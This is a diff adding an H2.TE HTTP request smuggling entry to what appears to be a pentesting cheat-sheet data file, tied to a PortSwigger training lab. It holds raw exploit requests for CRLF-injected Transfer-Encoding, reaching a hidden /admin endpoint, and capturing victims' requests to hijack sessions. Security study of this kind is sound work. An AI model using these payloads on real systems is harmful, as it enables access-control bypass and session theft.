@@ -542,6 +542,93 @@ csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test
     - [ ] If it times out, the request wasn't large enough to fill the smuggled \`Content-Length\` - **reduce** it and try again
 - [ ] Extract the victim's session cookie and hijack their session
 ##### END REQUEST SMUGGLING: Capture user request (CL.TE)`
+            },
+            {
+                title: "'HTTP request smuggling' attack - H2.TE",
+                explanation: "Use 'HTTP' request smuggling to exploit a H2.TE vulnerability",
+                language: "language-markdown",
+                command: "HTTP request smuggling # H2.TE exploitation, http/ 2",
+                command_variation: `##### REQUIREMENTS:
+- Front-end supports HTTP/2 and downgrades to HTTP/1.1 when forwarding to the back-end.
+- Front-end does **not** strip or validate CRLF characters (\`\\r\\n\`) inside HTTP/2 header values.
+
+##### REFERENCE:
+- https://portswigger.net/web-security/request-smuggling/advanced/lab-request-smuggling-h2-request-smuggling-via-crlf-injection
+
+##### DESCRIPTION:
+HTTP/2 uses length-prefixed binary framing, so \`\\r\\n\` inside a header value has no structural meaning on the wire. When a vulnerable front-end downgrades the request to HTTP/1.1, it copies that value into a text-based header line - and the embedded \`\\r\\n\` becomes a real header terminator. This lets you smuggle a \`Transfer-Encoding: chunked\` header past front-end controls, creating a CL.TE-equivalent desync (H2.TE).
+
+##### -  START identifying H2.TE via CRLF injection
+> Detect
+|--Request:
+|\tPOST / HTTP/2
+|\tHost: <TARGET>
+|\tcontent-type: application/x-www-form-urlencoded
+|\tfoo: bar\\r\\nTransfer-Encoding: chunked
+|\t \\r\\n
+|\t 0\\r\\n
+|\t \\r\\n
+|\t GET /404 HTTP/1.1\\r\\n
+|\t X-Ignore: x
+
+|\t|--follow-up returns 404 on smuggled path\t----->\tH2.TE (CL.TE equivalent)
+|\t|--follow-up returns normal response\t\t----->\tfrontend strips CRLF (not vulnerable)
+|\t|--request rejected / 400\t\t\t\t\t----->\tfrontend validates header values (not vulnerable)
+##### -  END identifying H2.TE via CRLF injection
+
+##### START EXPLOITATION
+**1. Proof of concept**
+In Burp Repeater, switch to HTTP/2. Open **Inspector** -> *Request headers* -> *Add*. Set \`Name: foo\` and \`Value: bar\\r\\nTransfer-Encoding: chunked\` (use Burp's \`\\r\\n\` insert, not literal characters). Send the request - it will appear "kettled" in Burp (headers no longer inspectable). Then send any normal follow-up request. A **404** on the follow-up confirms the desync.
+\`\`\`http
+POST / HTTP/2
+Host: <TARGET>
+content-type: application/x-www-form-urlencoded
+foo: bar\\r\\nTransfer-Encoding: chunked
+\\r\\n
+0\\r\\n
+\\r\\n
+GET /testfake404 HTTP/1.1\\r\\n
+X-Ignore: x
+\`\`\`
+**2 hidden enpoint payload (comparable to CL.TE)**
+The smuggled \`GET /admin\` is framed by the injected \`Transfer-Encoding: chunked\`. The \`0\\r\\n\\r\\n\` terminates the chunked body from the front-end's perspective; everything after sits in the back-end's socket buffer and gets parsed as the next request.
+\`\`\`http
+POST / HTTP/2
+Host: <TARGET>
+content-type: application/x-www-form-urlencoded
+foo: bar\\r\\nTransfer-Encoding: chunked
+\\r\\n
+0\\r\\n
+\\r\\n
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+X-Ignore: x
+\`\`\`
+**3 capture user request payload (comparable to CL.TE)**
+The smuggled POST stores the victim's next request on the back-end. The attacker retrieves it, extracts the session cookie, and hijacks the session. Tune Content-Length to control how much of the victim's request gets captured.
+\`\`\`http
+POST / HTTP/2
+Host: <TARGET>
+content-type: application/x-www-form-urlencoded
+foo: bar\\r\\nTransfer-Encoding: chunked
+\\r\\n
+0\\r\\n
+\\r\\n
+POST / HTTP/1.1
+Host: 0a7c00b103ffc941807d1cdf00e700fb.web-security-academy.net
+Cookie: session=DeaCv0vjiuXaLa9IAcJ3VaZX6cmASagL;
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 200
+\\r\\n
+search=sup
+\`\`\`
+##### END EXPLOITATION
+
+##### NOTES
+- [ ] If \`Transfer-Encoding\` is normalized, try smuggling \`Content-Length\` instead (H2.CL variant).
+- [ ] Some front-ends validate the header **name** but not the **value** - always test value-based CRLF first.
+- [ ] Once H2.TE is confirmed, all classic CL.TE techniques apply: bypass front-end controls, capture victim requests, reflected XSS via smuggling, cache poisoning.`
             }
 
             // {
